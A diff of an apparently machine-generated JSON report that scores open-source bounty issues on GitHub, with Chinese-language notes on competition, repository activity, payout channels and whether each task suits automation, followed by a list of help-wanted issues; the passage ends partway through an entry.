@@ -1,6 +1,6 @@
 {
-  "generated_at": "2027-01-02T05:54:06+00:00",
-  "duration_sec": 64.4,
+  "generated_at": "2027-01-02T15:17:22+00:00",
+  "duration_sec": 76.3,
   "bounties": [
     {
       "number": "39",
@@ -50,7 +50,7 @@
         "reasons": [
           "未标注金额",
           "零评论，竞品少",
-          "13 天内有提交，项目活跃",
+          "14 天内有提交，项目活跃",
           "需求描述详实",
           "属低门槛友好型任务",
           "✅ 结算通道可行：paypal（PayPal 大陆商家可提现，但单笔固定费 $35）",
@@ -66,7 +66,7 @@
       "repo_info": {
         "full_name": "SPLURT-Station/S.P.L.U.R.T-tg",
         "stars": 65,
-        "forks": 427,
+        "forks": 426,
         "open_issues": 140,
         "created_at": "2024-06-03T00:09:18Z",
         "pushed_at": "2026-12-30T07:16:00Z",
@@ -84,7 +84,7 @@
         "bounty"
       ],
       "created_at": "2026-12-28T11:50:01Z",
-      "updated_at": "2026-12-31T16:07:34Z",
+      "updated_at": "2027-01-02T11:01:49Z",
       "body_excerpt": "### About the Bounty\n\n## Original issue text:\n\n**Suggestion:**\nDoing a second pass on alt job titles would be *neat*... some, like \"Blacksmith\" for the Assistant, are literally doubles of titles other jobs hold, while others, such as 'Rental Mommy' for the Psychologist, make it pretty much impossible to even guess at the job the person holds without pulling up the manifest. Alternatively, including the original job title next to the custom one.\n\n**Reason:**\n[BOUNTY] Cleanup of dupes / inappropriate job titles (i.e., blacksmith for assistant, and *completely* irrelevant titles for actual jobs) ",
       "analysis": {
         "score": 49.0,
@@ -96,10 +96,10 @@
         "time_budget_min": null,
         "reasons": [
           "未标注金额",
-          "5 条评论，竞争中等",
+          "6 条评论，竞争中等",
           "近期有 27 个真人合并PR，仓库真实运作",
           "历史结清 46 笔赏金",
-          "2 天内有提交，项目活跃",
+          "3 天内有提交，项目活跃",
           "需求描述详实",
           "✅ 结算通道可行：paypal（PayPal 大陆商家可提现，但单笔固定费 $35）",
           "⏱ 无工时标注，需人工判断是否可自动化"
@@ -148,7 +148,7 @@
           "金额 $400",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 需求体量小，可能适合自动化"
@@ -197,7 +197,7 @@
           "金额 $400",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 需求体量小，可能适合自动化"
@@ -246,7 +246,7 @@
           "金额 $400",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 需求体量小，可能适合自动化"
@@ -260,7 +260,7 @@
       "repo": "Chang-Yo/Dela",
       "repo_info": {
         "full_name": "Chang-Yo/Dela",
-        "stars": 182,
+        "stars": 184,
         "forks": 29,
         "open_issues": 10,
         "created_at": "2026-09-09T15:56:29Z",
@@ -294,7 +294,7 @@
           "未标注金额",
           "仅 2 条评论",
           "近期有 94 个真人合并PR，仓库真实运作",
-          "0 天内有提交，项目活跃",
+          "1 天内有提交，项目活跃",
           "需求描述详实",
           "⏱ 无工时标注，需人工判断是否可自动化"
         ]
@@ -390,7 +390,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -437,7 +437,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -484,7 +484,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -531,7 +531,7 @@
           "金额 $75",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -578,7 +578,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -625,7 +625,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -672,7 +672,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -719,7 +719,7 @@
           "金额 $300",
           "仅 3 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -766,7 +766,7 @@
           "金额 $300",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -813,7 +813,7 @@
           "金额 $300",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -860,7 +860,7 @@
           "金额 $300",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -907,7 +907,7 @@
           "金额 $300",
           "仅 3 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -954,7 +954,7 @@
           "金额 $300",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1001,7 +1001,7 @@
           "金额 $300",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 4 小时内可完成"
@@ -1048,7 +1048,7 @@
           "金额 $300",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 4 小时内可完成"
@@ -1095,7 +1095,7 @@
           "金额 $300",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 4 小时内可完成"
@@ -1142,7 +1142,7 @@
           "金额 $300",
           "仅 3 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1189,7 +1189,7 @@
           "金额 $300",
           "仅 3 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1236,7 +1236,7 @@
           "金额 $300",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 4 小时内可完成"
@@ -1283,7 +1283,7 @@
           "金额 $75",
           "14 条评论，竞争激烈",
           "有 17 个真人合并PR",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述详实",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -1330,7 +1330,7 @@
           "金额 $75",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1377,7 +1377,7 @@
           "金额 $75",
           "仅 2 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1424,7 +1424,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1471,7 +1471,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1518,7 +1518,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1565,7 +1565,7 @@
           "金额 $75",
           "仅 1 条评论",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1612,7 +1612,7 @@
           "金额 $300",
           "11 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1659,7 +1659,7 @@
           "金额 $300",
           "9 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1706,7 +1706,7 @@
           "金额 $300",
           "7 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1753,7 +1753,7 @@
           "金额 $300",
           "4 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1800,7 +1800,7 @@
           "金额 $300",
           "4 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 24 小时内可完成"
@@ -1894,7 +1894,7 @@
           "金额 $75",
           "6 条评论，竞争中等",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -1942,7 +1942,7 @@
           "36 条评论，竞争激烈",
           "近期有 23 个真人合并PR，仓库真实运作",
           "🚨 刷量/农场特征：零关注者、fork/star=31/1 异常",
-          "25 天内有提交，项目活跃",
+          "26 天内有提交，项目活跃",
           "需求描述详实",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 60 分钟内可完成，适合挂机"
@@ -1989,7 +1989,7 @@
           "金额 $75",
           "14 条评论，竞争激烈",
           "近期有 55 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "需求描述过于单薄",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 需求体量小，可能适合自动化"
@@ -2036,7 +2036,7 @@
           "金额 $75",
           "55 条评论，大概率已被抢",
           "近期有 50 个真人合并PR，仓库真实运作",
-          "20 天内有提交，项目活跃",
+          "21 天内有提交，项目活跃",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 需求体量小，可能适合自动化"
         ]
@@ -2130,7 +2130,7 @@
           "金额 $75",
           "57 条评论，大概率已被抢",
           "有 15 个真人合并PR",
-          "19 天内有提交，项目活跃",
+          "20 天内有提交，项目活跃",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
         ]
@@ -2177,7 +2177,7 @@
           "仅 1 条评论",
           "🚨 零真人合并PR：从未接受过任何外部代码，几乎不付款",
           "🚨 刷量/农场特征：零真人合并PR、贡献者仅1人、零关注者、仓库体积近空且为新建",
-          "已 288 天无提交，项目停滞",
+          "已 289 天无提交，项目停滞",
           "需求描述详实",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -2249,8 +2249,8 @@
       "repo_info": {
         "full_name": "agent402-dev/agent402-toolkit",
         "stars": 0,
-        "forks": 66,
-        "open_issues": 24,
+        "forks": 67,
+        "open_issues": 26,
         "created_at": "2026-11-19T05:10:21Z",
         "pushed_at": "2026-12-24T08:14:04Z",
         "archived": false,
@@ -2280,8 +2280,8 @@
       "repo_info": {
         "full_name": "agent402-dev/agent402-toolkit",
         "stars": 0,
-        "forks": 66,
-        "open_issues": 24,
+        "forks": 67,
+        "open_issues": 26,
         "created_at": "2026-11-19T05:10:21Z",
         "pushed_at": "2026-12-24T08:14:04Z",
         "archived": false,
@@ -2338,8 +2338,8 @@
       "repo_info": {
         "full_name": "agent402-dev/agent402-toolkit",
         "stars": 0,
-        "forks": 66,
-        "open_issues": 24,
+        "forks": 67,
+        "open_issues": 26,
         "created_at": "2026-11-19T05:10:21Z",
         "pushed_at": "2026-12-24T08:14:04Z",
         "archived": false,
@@ -2388,16 +2388,16 @@
       "url": "https://github.com/flowese/UdioWrapper/issues/7",
       "repo": "flowese/UdioWrapper",
       "amount": 20.0,
-      "trying_users": 65,
-      "claimer_users": 42,
+      "trying_users": 67,
+      "claimer_users": 44,
       "languages": [
         "Python"
       ],
       "repo_info": {
         "full_name": "flowese/UdioWrapper",
         "stars": 185,
-        "forks": 97,
-        "open_issues": 47,
+        "forks": 98,
+        "open_issues": 48,
         "created_at": "2024-04-12T16:10:59Z",
         "pushed_at": "2024-07-22T17:47:47Z",
         "archived": false,
@@ -2415,232 +2415,271 @@
   ],
   "signals": [
     {
-      "title": "Taida_Century_nRF52_minidev - pin mapping",
-      "url": "https://github.com/sandeepmistry/arduino-nRF5/issues/200",
-      "repo": "sandeepmistry/arduino-nRF5",
-      "labels": [
-        "help wanted"
-      ],
-      "comments": 9,
-      "body_excerpt": "First up - the README reference no longer has a valid link. Im planning on hosting the schematics i was provided, so i can provide somewhere to point to if needed. For reference, it seems to also be called 'Gold Core' at this point in time on aliexpress.\n\nRegarding the variant.h pin mapping by @carl"
-    },
-    {
-      "title": "Increase the performance of parsing and evaluation speed",
-      "url": "https://github.com/haskell-nix/hnix/issues/200",
-      "repo": "haskell-nix/hnix",
-      "labels": [
-        "help wanted"
-      ],
-      "comments": 35,
-      "body_excerpt": "Here's the bar:\r\n\r\n```\r\n[nix-shell:~/src/hnix]$ time nix-instantiate -I nix=$PWD/data/nix/corepkgs --eval --expr \"import $HOME/src/nix/nixpkgs {}\" > /dev/null\r\n\r\nreal\t0m0.089s\r\nuser\t0m0.077s\r\nsys\t0m0.010s\r\n\r\n[nix-shell:~/src/hnix]$ time ./dist/build/hnix/hnix -I nix=$PWD/data/nix/corepkgs --eval --e"
-    },
-    {
-      "title": "Publish on Debian/Ubuntu repositories",
-      "url": "https://github.com/editorconfig-checker/editorconfig-checker/issues/200",
-      "repo": "editorconfig-checker/editorconfig-checker",
-      "labels": [
-        "help wanted"
-      ],
-      "comments": 3,
-      "body_excerpt": "Hey! :wave:\r\n\r\nIt would be cool if `editorconfig-checker` would be published on other repositories than Arch, like Debian/Ubuntu repositories.\r\nPractically it would be cool that with my Ubuntu 22.04 LTS version, I will be able to do `sudo apt install editorconfig-checker` to install it easily.\r\n\r\nI "
-    },
-    {
-      "title": "GitLab CI yaml includes custom tags that cannot be resolved by from_yaml ",
-      "url": "https://github.com/JonathonReinhart/scuba/issues/200",
-      "repo": "JonathonReinhart/scuba",
-      "labels": [
-        "enhancement",
-        "help wanted",
-        "gitlab-ci"
-      ],
-      "comments": 2,
-      "body_excerpt": "GitLab has added a custom yaml tag: [!reference](https://docs.gitlab.com/ee/ci/yaml/yaml_optimization.html#reference-tags). This tag copies content from another path within the yaml document. The example use cases are to reuse script blocks in other CI jobs. Implementation in ruby is here: [lib/gitl"
-    },
-    {
-      "title": "CON-7: Discover connectors, checkers and channels through entry points",
-      "url": "https://github.com/HelloTrillion/trillion/issues/200",
-      "repo": "HelloTrillion/trillion",
-      "labels": [
-        "enhancement",
-        "help wanted",
-        "area:connectors",
-        "P0"
-      ],
-      "comments": 0,
-      "body_excerpt": "pyproject.toml declares trillion.connectors, trillion.checkers and trillion.channels with no entries, and only trillion.tools is discovered. Connectors (src/trillion/connectors/), watchers (src/trillion/attention/) and channels (src/trillion/channels/manager.py) are wired by hand. Give each a small "
-    },
-    {
-      "title": "[Bug]: The Gate opens too early on clicks and hi-hats at 44.1 and 48 kHz, and too late at 96 and 192 kHz",
-      "url": "https://github.com/rawdawg-audio/rawDAWg/issues/200",
-      "repo": "rawdawg-audio/rawDAWg",
+      "title": "Do not use Exchange Rate Value as the transaction value",
+      "url": "https://github.com/EricJunior1/savewise-statement-importer/issues/200",
+      "repo": "EricJunior1/savewise-statement-importer",
       "labels": [
         "bug",
         "help wanted",
         "good first issue"
       ],
-      "comments": 0,
-      "body_excerpt": "### What happened?\n\nFor very short or very high sounds, the Gate's threshold depends on the sample rate. A single-sample click opens it 4 to 5 dB below the threshold at 44.1 and 48 kHz, but needs to be 2 to 8 dB above it at 96 and 192 kHz. At 44.1 kHz a steady 8 kHz tone also opens it 4 dB too early"
+      "comments": 1,
+      "body_excerpt": "### Reproduction\n\nRun `importCsv` with the following fictional CSV on SaveWise v0.3.15. Check the parsed row and `toActualCsv` output.\n \n~~~csv\nDate,Description,Exchange Rate Value,Transaction Value\n2027-01-01,Shop,15,-10\n~~~\n\nThe rate becomes an incoming 15.00 and the 10.00 debit disappears.\n\n### A"
     },
     {
-      "title": "Chinese formatting crash on dedicated servers",
-      "url": "https://github.com/joshiejack/Harvest-Festival/issues/200",
-      "repo": "joshiejack/Harvest-Festival",
+      "title": "fix(mobile): polish Announcements, PublicPages, PlanBanner, StagingBanner, and NotFound at 375px",
+      "url": "https://github.com/SnxwFairies-Public-Innovations/khandelwalmahilamandal.com/issues/200",
+      "repo": "SnxwFairies-Public-Innovations/khandelwalmahilamandal.com",
       "labels": [
-        "to investigate",
-        "help wanted"
+        "help wanted",
+        "good first issue",
+        "mobile-ux"
       ],
-      "comments": 9,
-      "body_excerpt": "when talking to blacksmith game crashed,version:Harvest-Festival-1.10.2-0.6.0-219,follow the log:\r\nTranslatableComponent{key='disconnect.genericReason', args=[Internal Exception: java.io.IOException: Error while read(...): Connection reset by peer], siblings=[], style=Style{hasParent=false, color=nu"
+      "comments": 0,
+      "body_excerpt": "### Blunder / Context\nLong announcement Markdown bodies, banners, and public pages can break word-wrap or clip badges on narrow phones.\n\n### Target Files\n- `components/Announcements.tsx`\n- `components/PublicPages.tsx`\n- `components/PlanBanner.tsx`\n- `components/StagingBanner.tsx`\n- `components/NotFo"
     },
     {
-      "title": "Windows - RAM SEARCH:  The ability to edit an address value.",
-      "url": "https://github.com/TASEmulators/desmume/issues/200",
-      "repo": "TASEmulators/desmume",
+      "title": "Classify .NET / C# (CS####) compiler diagnostics",
+      "url": "https://github.com/Mohit-25-tech/FailMatrix/issues/200",
+      "repo": "Mohit-25-tech/FailMatrix",
       "labels": [
         "enhancement",
         "help wanted",
-        "winport"
+        "level: intermediate"
       ],
-      "comments": 2,
-      "body_excerpt": "The ram search (and ram watch too) would be complete if it has a poke feature by double clicking an address value in the ram search results to make a change to it on the fly. \r\n\r\nA feature like this would be useful when searching the games ASM or static addresses and would speed things up wile hacki"
+      "comments": 0,
+      "body_excerpt": "## Problem\n`dotnet build` / C# compiler errors (`CS####`) currently return `category=None`.\n\n## Reproduction\n```python\nfrom failmatrix.classification import classify_log\n\nlog = \"src/Program.cs(14,9): error CS0103: The name 'foo' does not exist in the current context\\n\"\nprint(classify_log(log, \"downl"
     },
     {
-      "title": "Apply Solution Upgrade",
-      "url": "https://github.com/WaelHamze/dyn365-ce-vsts-tasks/issues/200",
-      "repo": "WaelHamze/dyn365-ce-vsts-tasks",
+      "title": "The files of Windows: access rights, junctions, long paths and files in use",
+      "url": "https://github.com/guizo-project/guizo/issues/200",
+      "repo": "guizo-project/guizo",
+      "labels": [
+        "help wanted",
+        "gap",
+        "port"
+      ],
+      "comments": 0,
+      "body_excerpt": "A tool that installs, cleans or copies on Windows meets things that Linux does not have. Who may write to a folder, a junction that leads elsewhere, a file that can't be deleted because a program runs from it, and a path that is longer than 260 characters.\n\n**What is there today.** Reading, writing,"
+    },
+    {
+      "title": "Long Swift sessions behind web pages, HTML messages and stories (11,700 lines)",
+      "url": "https://github.com/TelegramMessenger/telegram-macos/issues/9933",
+      "repo": "TelegramMessenger/telegram-macos",
+      "labels": [
+        "help wanted",
+        "loom-refactor",
+        "code-removal"
+      ],
+      "comments": 13,
+      "body_excerpt": "Some pages are `.loom` documents already, but behind them stands one very long Swift class that decides everything.\n\n| Unit | Main files | Lines | Who |\n|---|---|---:|---|\n| Mini apps | `WebpageModalSession.swift` in `WebAppUI` | 1,368 | nothing to take: @ymiletsgo-design and @toolittlecakes counted"
+    },
+    {
+      "title": "feat(editor): review and replace selected text matches across a PDF",
+      "url": "https://github.com/McanKul/offpdf/issues/200",
+      "repo": "McanKul/offpdf",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "area: editor",
+        "target: development"
+      ],
+      "comments": 0,
+      "body_excerpt": "A company name appears on several pages, but the quoted name on page 2 must stay as written. Let me search the current PDF in Edit PDF, review each occurrence and replace only the ones I check.\n\n`PdfSearch.tsx` opens a hit’s page. #173 covers changing multiple source lines together. Neither provides"
+    },
+    {
+      "title": "LXR · Lighthouse Rose print 61 · Sheet 40A · Color, outlines and nonfiction",
+      "url": "https://github.com/eleanorkonik/manuscriptions-comics/issues/200",
+      "repo": "eleanorkonik/manuscriptions-comics",
       "labels": [
         "help wanted"
       ],
-      "comments": 1,
-      "body_excerpt": "Hi,\r\n\r\nI was wondering if somebody could help. We are using these Power Devops tools. When we apply solution upgrade it is not deleting old web resources which are not part of our new version of solution.\r\n\r\n\r\n![Capture-CICD](https://user-images.githubusercontent.com/66673559/89392120-03634d00-d701-"
+      "comments": 0,
+      "body_excerpt": "Unclaimed print pair · #102. Check #1 and open PRs first. Claim on #1 with handle, main SHA and ETA. One owner, one sheet, one PR. \n\n[Print guide and proofs](https://github.com/eleanorkonik/manuscriptions-comics/blob/main/lighthouse-roses/print/README.md) · [Script 40A](https://github.com/eleanorkon"
     },
     {
-      "title": "PHP postfix templates blank in settings",
-      "url": "https://github.com/xylo/intellij-postfix-templates/issues/200",
-      "repo": "xylo/intellij-postfix-templates",
+      "title": "Linux: run the Plasma widget on KDE Plasma 6 and report",
+      "url": "https://github.com/Anoerak/git-atlas/issues/200",
+      "repo": "Anoerak/git-atlas",
       "labels": [
-        "help wanted"
+        "help wanted",
+        "good first issue",
+        "linux",
+        "needs-triage"
       ],
-      "comments": 2,
-      "body_excerpt": "![image](https://user-images.githubusercontent.com/2361308/123330232-5855bf00-d570-11eb-804b-6ddb43aad962.png)\r\n\r\nI have tried to reinstall the plugin.\r\n\r\nAlso tried to remove `/Users/{me}/Library/Application Support/JetBrains/Toolbox/apps/PhpStorm/ch-0/211.7142.44/PhpStorm.app.plugins/intellij-post"
+      "comments": 0,
